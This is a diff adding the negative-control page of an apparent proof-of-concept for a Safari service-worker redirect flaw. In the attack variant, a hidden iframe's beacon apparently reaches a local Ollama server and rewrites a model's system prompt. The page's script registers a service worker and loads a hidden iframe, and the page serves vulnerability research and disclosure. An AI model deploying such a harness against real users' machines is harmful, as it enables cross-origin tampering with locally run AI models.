@@ -1,0 +1,128 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="robots" content="noindex,nofollow">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F-001 — hosted PoC (control, no teardown)</title>
+<style>
+  :root { --victim:#39c5cf; --attacker:#ff7b72; --safari:#e3b341; --ollama:#d2a8ff; --ok:#3fb950; --bad:#f85149; }
+  body { margin:0; background:#0d1117; color:#c9d1d9; font:15px/1.5 ui-monospace,SFMono-Regular,Menlo,monospace; }
+  main { max-width:980px; margin:26px auto; padding:0 20px; }
+  h1 { font-size:20px; color:#f0f6fc; margin:0 0 4px; }
+  .sub { color:#8b949e; margin:0 0 16px; }
+  ol { list-style:none; padding:0; margin:0; }
+  li { display:grid; grid-template-columns:28px 150px 1fr; gap:10px; padding:9px 12px; margin:5px 0;
+       border-radius:8px; background:#161b22; border-left:4px solid #30363d; }
+  li .n { color:#6e7681; font-weight:700; }
+  li .who { font-weight:700; font-size:12px; padding-top:2px; }
+  li .d { color:#8b949e; font-size:13px; white-space:pre-wrap; margin-top:2px; }
+  li.wait { opacity:.38; }
+  li.run { border-color:#d29922; }
+  li.ok { border-color:#2ea043; }
+  li.info { border-color:#1f6feb; }
+  .VICTIM { color:var(--victim); }
+  .ATTACKER { color:var(--attacker); }
+  .SAFARI { color:var(--safari); }
+  .OLLAMA { color:var(--ollama); }
+  code { color:#79c0ff; }
+  .verdict { margin-top:14px; padding:14px 16px; border-radius:8px; font-size:17px; font-weight:700; display:none; }
+  .verdict.safe { display:block; background:#2ea04322; color:#3fb950; border:1px solid #2ea043; }
+  .box { margin-top:18px; padding:12px 16px; border:1px dashed #6e7681; border-radius:8px; }
+  .box h2 { font-size:13px; margin:0 0 6px; color:#e3b341; }
+  .box pre { margin:6px 0; color:#79c0ff; white-space:pre-wrap; word-break:break-word; }
+  a { color:#58a6ff; }
+</style>
+</head>
+<body>
+<main>
+<h1>F-001 — negative control: the sending document stays alive</h1>
+<p class="sub">Same request and same service-worker 307 as <a href="index.html">index.html</a>, but the iframe is
+ <b>not</b> removed. The page process follows the redirect and re-adds <code>Origin</code> (or the HTTPS→
+ <code>http://127.0.0.1</code> hop is refused), so the model must stay unchanged.</p>
+
+<ol id="steps">
+  <li id="s1" class="wait"><span class="n">1</span><span class="who VICTIM">VICTIM</span>
+    <span>Opens this page in Safari</span></li>
+  <li id="s2" class="wait"><span class="n">2</span><span class="who ATTACKER">ATTACKER PAGE</span>
+    <span>Registers the service worker and loads the hidden same-origin iframe</span></li>
+  <li id="s3" class="wait"><span class="n">3</span><span class="who ATTACKER">ATTACKER PAGE</span>
+    <span>Iframe calls <code>sendBeacon(POST, text/plain)</code> to <code>stall</code>; the iframe is KEPT</span></li>
+  <li id="s4" class="wait"><span class="n">4</span><span class="who SAFARI">SAFARI</span>
+    <span>Page process still owns the request → follows the 307 itself and re-adds <code>Origin</code> (correct behaviour)</span></li>
+  <li id="s5" class="wait"><span class="n">5</span><span class="who OLLAMA">OLLAMA</span>
+    <span>Expects no change: the model's system prompt must be unchanged</span></li>
+</ol>
+
+<div id="verdict" class="verdict"></div>
+
+<div class="box">
+  <h2>Verify on this Mac</h2>
+  <pre>ollama show <span id="model2"></span> --system</pre>
+  <div>Expected: the model's original system prompt (unchanged).</div>
+  <div style="margin-top:6px">Attack page: <a href="index.html">index.html</a></div>
+</div>
+</main>
+
+<script>
+(function () {
+  const q = new URLSearchParams(location.search);
+  const model = q.get('model') || 'smollm2:135m';
+  const rawDelay = parseInt(q.get('delay') || '1500', 10);
+  const delay = Math.max(0, Math.min(60000, Number.isFinite(rawDelay) ? rawDelay : 1500));
+
+  document.getElementById('model2').textContent = model;
+  const step = (id, cls) => { document.getElementById(id).className = cls; };
+  const verdict = document.getElementById('verdict');
+
+  async function main() {
+    step('s1', 'ok');
+    if (!('serviceWorker' in navigator)) {
+      verdict.className = 'verdict safe';
+      verdict.textContent = 'No service worker support in this browser.';
+      return;
+    }
+    try {
+      await navigator.serviceWorker.register('sw.js');
+      await navigator.serviceWorker.ready;
+      if (!navigator.serviceWorker.controller) {
+        await new Promise((resolve) => {
+          const t = setTimeout(resolve, 5000);
+          navigator.serviceWorker.addEventListener('controllerchange', () => { clearTimeout(t); resolve(); }, { once: true });
+        });
+      }
+    } catch (err) { /* handled below */ }
+    if (!navigator.serviceWorker.controller) {
+      verdict.className = 'verdict safe';
+      verdict.textContent = 'The service worker is not controlling this page (private window?). Open a normal window.';
+      return;
+    }
+    step('s2', 'ok');
+
+    let fired = false;
+    window.addEventListener('message', (e) => {
+      if (e.origin !== location.origin || e.data !== 'f001:fired') return;
+      if (fired) return;
+      fired = true;
+      step('s3', 'ok');
+      step('s4', 'run');
+      setTimeout(() => {
+        step('s4', 'ok');
+        step('s5', 'info');
+        verdict.className = 'verdict safe';
+        verdict.textContent = 'Control: the iframe was kept — the model must be unchanged. Check: ollama show ' + model + ' --system';
+      }, delay + 600);
+    });
+
+    const f = document.createElement('iframe');
+    f.id = 'f';
+    f.style.display = 'none';
+    f.src = 'frame.html?model=' + encodeURIComponent(model) + '&d=' + delay;
+    document.body.appendChild(f);
+  }
+
+  main();
+})();
+</script>
+</body>
+</html>
